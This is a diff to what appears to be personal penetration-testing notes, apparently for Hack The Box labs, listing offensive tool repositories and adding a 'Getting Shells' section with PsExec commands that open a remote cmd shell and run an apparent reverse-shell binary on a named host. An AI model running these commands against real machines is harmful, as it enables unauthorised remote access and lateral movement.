@@ -6,3 +6,9 @@ Binaries references:
 * https://github.com/A1vinSmith/PowerSharpPack <- May convert to .exe by following HTB/Outdated
 * https://github.com/A1vinSmith/static-binaries
 * https://github.com/A1vinSmith/static-binaries-1/tree/master
+
+Getting Shells:
+```cmd
+Psexec64.exe -accepteula \rdc02.comply.com cmd
+Psexec64.exe -accepteula \\rdc02.comply.com c:\windows\rs.exe
+```
